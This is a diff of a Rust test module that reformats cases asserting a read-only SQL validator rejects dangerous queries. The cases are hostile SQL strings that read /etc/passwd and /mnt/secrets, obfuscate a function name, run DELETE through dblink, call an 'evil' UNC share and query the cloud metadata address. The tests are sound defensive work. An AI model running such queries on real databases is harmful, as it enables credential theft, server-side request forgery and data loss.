@@ -2630,15 +2630,39 @@ mod tests {
         }
         // 3) Forbidden PG/MySQL/MSSQL/Oracle/Databricks/Snowflake functions & MSSQL [...] unquoting.
         for fn_blocked in [
-            ("SELECT pg_read_file('/etc/passwd')", SqlReadOnlyDialect::Postgres),
-            ("SELECT U&\"pg_read_file\"('/etc/passwd')", SqlReadOnlyDialect::Postgres),
-            ("SELECT dblink_exec('host=127.0.0.1', 'DELETE FROM t')", SqlReadOnlyDialect::Postgres),
+            (
+                "SELECT pg_read_file('/etc/passwd')",
+                SqlReadOnlyDialect::Postgres,
+            ),
+            (
+                "SELECT U&\"pg_read_file\"('/etc/passwd')",
+                SqlReadOnlyDialect::Postgres,
+            ),
+            (
+                "SELECT dblink_exec('host=127.0.0.1', 'DELETE FROM t')",
+                SqlReadOnlyDialect::Postgres,
+            ),
             ("SELECT LOAD_FILE('/etc/passwd')", SqlReadOnlyDialect::MySql),
-            ("SELECT * FROM sys.[fn_get_audit_file]('\\\\evil\\s\\*', DEFAULT, DEFAULT)", SqlReadOnlyDialect::MsSql),
-            ("SELECT * FROM sys.[dm_os_file_exists]('C:\\Windows\\win.ini')", SqlReadOnlyDialect::MsSql),
-            ("SELECT UTL_HTTP.REQUEST('http://169.254.169.254/') FROM DUAL", SqlReadOnlyDialect::Oracle),
-            ("SELECT SYSTEM$CANCEL_QUERY('abc')", SqlReadOnlyDialect::Generic),
-            ("SELECT * FROM read_files('/mnt/secrets')", SqlReadOnlyDialect::Generic),
+            (
+                "SELECT * FROM sys.[fn_get_audit_file]('\\\\evil\\s\\*', DEFAULT, DEFAULT)",
+                SqlReadOnlyDialect::MsSql,
+            ),
+            (
+                "SELECT * FROM sys.[dm_os_file_exists]('C:\\Windows\\win.ini')",
+                SqlReadOnlyDialect::MsSql,
+            ),
+            (
+                "SELECT UTL_HTTP.REQUEST('http://169.254.169.254/') FROM DUAL",
+                SqlReadOnlyDialect::Oracle,
+            ),
+            (
+                "SELECT SYSTEM$CANCEL_QUERY('abc')",
+                SqlReadOnlyDialect::Generic,
+            ),
+            (
+                "SELECT * FROM read_files('/mnt/secrets')",
+                SqlReadOnlyDialect::Generic,
+            ),
         ] {
             assert!(
                 check_custom_sql_for_dialect(fn_blocked.0, fn_blocked.1).is_err(),
